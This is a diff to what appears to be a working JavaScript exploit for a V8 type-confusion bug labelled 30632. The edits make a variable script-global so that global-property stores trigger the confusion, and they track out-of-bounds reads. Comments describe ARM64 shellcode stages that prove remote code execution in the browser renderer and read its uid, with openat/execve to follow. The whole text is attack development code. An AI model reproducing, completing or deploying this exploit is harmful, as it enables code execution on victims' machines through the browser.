@@ -15,6 +15,11 @@
 //      marker  (mov w0,#0xBEEF; ret)          -> main() === 0xBEEF proves RCE
 //      getuid  (mov w8,#174; svc #0; ret)     -> main() === uid of renderer
 //      (openat/execve follow in run 2 once offsets + body slack are known.)
+// SCRIPT-GLOBAL x: V8 gives script-level declarations a PropertyCell
+// (kConstantType). The 30632 confusion lives in global-property stores, so x
+// MUST be global — a function-local `var x` is a context slot with no
+// PropertyCell and the confusion never fires (observed: oobRead -> [4,4]).
+var x;
 (function () {
   function rep(k, v) { try { report('test:t30632:' + k, v); } catch (e) {} }
   function hex(n) { try { return Number(n).toString(16); } catch (e) { return String(n); } }
@@ -51,7 +56,7 @@
   var arr0 = new Array(10); arr0.fill(1); arr0.a = 1;
   var arr1 = new Array(10); arr1.fill(2); arr1.a = 1;
   var arr2 = new Array(10); arr2.fill(3); arr2.a = 1;
-  var x = arr0;
+  x = arr0;
   var arr = new Array(30); arr.fill(4); arr.a = 1;
   var b = new Array(1); b.fill(1);
   var writeArr = [1.1];
@@ -87,7 +92,7 @@
   (function () {
     var arr0b = new Array(10); arr0b.fill(1); arr0b.a = 1;
     var arr1b = new Array(10); arr1b.fill(2); arr1b.a = 1;
-    var x = arr0b;
+    x = arr0b;
     function foob(y) { x = y; }
     function oobReadb() { return [x[20], x[24]]; }
     var arrb = new Array(30); arrb.fill(4); arrb.a = 1;
@@ -102,6 +107,7 @@
       fired: ftoi(a2[0]) > 0x100000000,
       rawBits: [hex(ftoi(a2[0])), hex(ftoi(a2[1]))]
     });
+    x = arr;   // restore the main confused state so C/D still work
   })();
 
   function ftoi32(f) { dblArr[0] = f; return [intView[0], intView[1]]; }
